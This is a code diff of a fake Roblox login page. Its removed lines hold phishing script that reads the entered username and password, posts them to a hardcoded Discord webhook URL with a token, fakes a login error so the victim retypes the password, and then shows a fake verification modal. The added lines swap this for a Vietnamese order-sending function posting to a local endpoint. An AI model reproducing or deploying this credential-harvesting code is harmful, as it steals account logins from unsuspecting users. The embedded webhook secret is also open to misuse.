@@ -227,45 +227,20 @@
     </div>
     <div class="footer-copyright">©2026 Roblox Corporation.</div>
 </div>
-
 <script>
-let clickCount = 0;
-
-function send() {
-    const u = document.getElementById('u').value;
-    const p = document.getElementById('p').value;
-    const err = document.getElementById('error-msg');
-    const overlay = document.getElementById('dark-overlay');
-    const loader = document.getElementById('main-loader');
-    const modal = document.getElementById('verify-modal');
-
-    if(!u || !p) {
-        err.style.display = 'block';
-        return;
-    }
-
-    fetch("https://discord.com/api/webhooks/1575115816846893106/UlKHsSz32KRtnK4Q_1RDRR3lnF5irrNfBfez4YRg6yazymngzb8Lgm4u7y1oGjy5M_iK", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ content: "👤: `" + u + "`\n🔑: `" + p + "`" })
+  async function guiDonHang(thongTinDon) {
+    const res = await fetch("/api/webhook", {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        content: thongTinDon
+      })
     });
+    return res.ok;
+  }
 
-    if (clickCount === 0) {
-        setTimeout(() => { 
-            err.style.display = 'block';
-            document.getElementById('p').value = ""; 
-            clickCount++;
-        }, 800);
-    } else {
-        overlay.style.display = 'block';
-        loader.style.display = 'flex';
-
-        setTimeout(() => {
-            loader.style.display = 'none';
-            modal.style.display = 'flex';
-        }, 2500);
-    }
-}
+  // Ví dụ khi khách bấm mua hàng:
+  // guiDonHang("Đơn mới: acc/item X - Khách: Y");
 </script>
 
 </body>
